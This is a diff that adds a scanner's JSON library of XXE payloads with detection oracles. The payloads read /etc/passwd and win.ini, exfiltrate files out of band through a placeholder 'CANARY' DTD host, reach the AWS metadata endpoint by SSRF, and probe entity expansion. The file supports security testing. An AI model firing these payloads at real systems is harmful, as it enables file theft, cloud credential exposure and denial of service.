@@ -1,0 +1,230 @@
+{
+  "schema_version": 2,
+  "category": "xxe",
+  "name": "XML External Entity",
+  "payloads": [
+    {
+      "id": "xxe_classic_passwd",
+      "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><root><data>&xxe;</data></root>",
+      "contexts": [
+        "xml_body"
+      ],
+      "severity": "critical",
+      "tags": [
+        "baseline",
+        "file-disclosure"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "root:[^:]*:0:0:"
+      },
+      "name": "Classic file disclosure (/etc/passwd)"
+    },
+    {
+      "id": "xxe_classic_win_ini",
+      "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///c:/windows/win.ini\">]><root><data>&xxe;</data></root>",
+      "contexts": [
+        "xml_body"
+      ],
+      "severity": "critical",
+      "tags": [
+        "windows",
+        "file-disclosure"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "\\[fonts\\]|\\[extensions\\]"
+      },
+      "name": "Windows file disclosure (win.ini)"
+    },
+    {
+      "id": "xxe_php_filter_base64",
+      "payload": "<?xml version=\"1.0\"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM \"php://filter/convert.base64-encode/resource=/etc/passwd\">]><root><data>&xxe;</data></root>",
+      "contexts": [
+        "xml_body"
+      ],
+      "severity": "critical",
+      "tags": [
+        "php",
+        "wrapper"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "[A-Za-z0-9+/]{60,}={0,2}"
+      },
+      "name": "PHP filter wrapper (handles binary/DTD-invalid bytes)"
+    },
+    {
+      "id": "xxe_external_dtd",
+      "payload": "<?xml version=\"1.0\"?><!DOCTYPE foo SYSTEM \"http://CANARY/xxe.dtd\"><root><data>&xxe;</data></root>",
+      "contexts": [
+        "xml_body"
+      ],
+      "severity": "high",
+      "tags": [
+        "oob",
+        "external-dtd"
+      ],
+      "oracle": {
+        "type": "oob"
+      },
+      "name": "External DTD load (OOB proof)"
+    },
+    {
+      "id": "xxe_parameter_entity_oob",
+      "payload": "<?xml version=\"1.0\"?><!DOCTYPE foo [<!ENTITY % file SYSTEM \"file:///etc/passwd\"><!ENTITY % dtd SYSTEM \"http://CANARY/xxe.dtd\">%dtd;]><root>&send;</root>",
+      "contexts": [
+        "xml_body"
+      ],
+      "severity": "critical",
+      "tags": [
+        "oob",
+        "blind",
+        "exfiltration"
+      ],
+      "oracle": {
+        "type": "oob"
+      },
+      "name": "Blind XXE with parameter entities (file exfil in DTD query)",
+      "description": "The canary DTD echoes the file content back in the request path. Quote, rather than newline, is used to keep payloads one-line."
+    },
+    {
+      "id": "xxe_error_based",
+      "payload": "<?xml version=\"1.0\"?><!DOCTYPE foo [<!ENTITY % file SYSTEM \"file:///etc/passwd\"><!ENTITY % eval \"<!ENTITY &#x25; error SYSTEM 'file:///nonexistent/%file;'>\">%eval;%error;]><root/>",
+      "contexts": [
+        "xml_body"
+      ],
+      "severity": "high",
+      "tags": [
+        "blind",
+        "error-leak"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "root:|No such file|failed to load external entity"
+      },
+      "name": "Error-based blind XXE (content in error message)"
+    },
+    {
+      "id": "xxe_ssrf_metadata",
+      "payload": "<?xml version=\"1.0\"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM \"http://169.254.169.254/latest/meta-data/\">]><root><data>&xxe;</data></root>",
+      "contexts": [
+        "xml_body"
+      ],
+      "severity": "critical",
+      "tags": [
+        "ssrf",
+        "cloud",
+        "aws"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "ami-id|instance-id|security-groups"
+      },
+      "name": "XXE → AWS metadata SSRF"
+    },
+    {
+      "id": "xxe_svg_upload",
+      "payload": "<?xml version=\"1.0\"?><!DOCTYPE svg [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><svg xmlns=\"http://www.w3.org/2000/svg\"><text>&xxe;</text></svg>",
+      "contexts": [
+        "xml_body"
+      ],
+      "severity": "critical",
+      "tags": [
+        "svg",
+        "upload"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "root:[^:]*:0:0:"
+      },
+      "name": "SVG image upload XXE",
+      "content_type": "image/svg+xml"
+    },
+    {
+      "id": "xxe_soap",
+      "payload": "<?xml version=\"1.0\"?><!DOCTYPE soap:Envelope [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><soap:Envelope xmlns:soap=\"http://www.w3.org/2003/05/soap-envelope\"><soap:Body><data>&xxe;</data></soap:Body></soap:Envelope>",
+      "contexts": [
+        "xml_body"
+      ],
+      "severity": "critical",
+      "tags": [
+        "soap"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "root:[^:]*:0:0:"
+      },
+      "name": "SOAP envelope XXE"
+    },
+    {
+      "id": "xxe_xinclude",
+      "payload": "<foo xmlns:xi=\"http://www.w3.org/2001/XInclude\"><xi:include parse=\"text\" href=\"file:///etc/passwd\"/></foo>",
+      "contexts": [
+        "xml_body"
+      ],
+      "severity": "high",
+      "tags": [
+        "xinclude",
+        "when-doctype-stripped"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "root:[^:]*:0:0:"
+      },
+      "name": "XInclude (works when DOCTYPE is stripped)"
+    },
+    {
+      "id": "xxe_billion_laughs_probe",
+      "payload": "<?xml version=\"1.0\"?><!DOCTYPE lolz [<!ENTITY lol \"lol\"><!ENTITY lol2 \"&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;\"><!ENTITY lol3 \"&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;\">]><root>&lol3;</root>",
+      "contexts": [
+        "xml_body"
+      ],
+      "severity": "medium",
+      "tags": [
+        "entity-expansion",
+        "dos-probe"
+      ],
+      "oracle": {
+        "type": "time_delay",
+        "seconds": 2
+      },
+      "name": "Entity expansion probe (entity expansion limits)",
+      "description": "A measurable delay or a 500 on a 3-level entity chain means expansion is not capped."
+    },
+    {
+      "id": "xxe_json_alternative",
+      "payload": "{\"__xml\":\"<?xml version=\\\"1.0\\\"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM \\\"file:///etc/passwd\\\">]><root><data>&xxe;</data></root>\"}",
+      "contexts": [
+        "json_body"
+      ],
+      "severity": "medium",
+      "tags": [
+        "json-bridge",
+        "parser-swap"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "root:[^:]*:0:0:"
+      },
+      "name": "JSON-to-XML parser swap"
+    },
+    {
+      "id": "xxe_legacy_oob_exfil",
+      "payload": "<?xml version=\"1.0\"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM \"http://CANARY/malicious.dtd\">]><foo>&xxe;</foo>",
+      "contexts": [
+        "xml_body"
+      ],
+      "severity": "critical",
+      "tags": [
+        "oob",
+        "legacy"
+      ],
+      "oracle": {
+        "type": "oob"
+      },
+      "name": "Legacy OOB exfiltration DTD",
+      "description": "Replace the target placeholder with the listener URL."
+    }
+  ]
+}
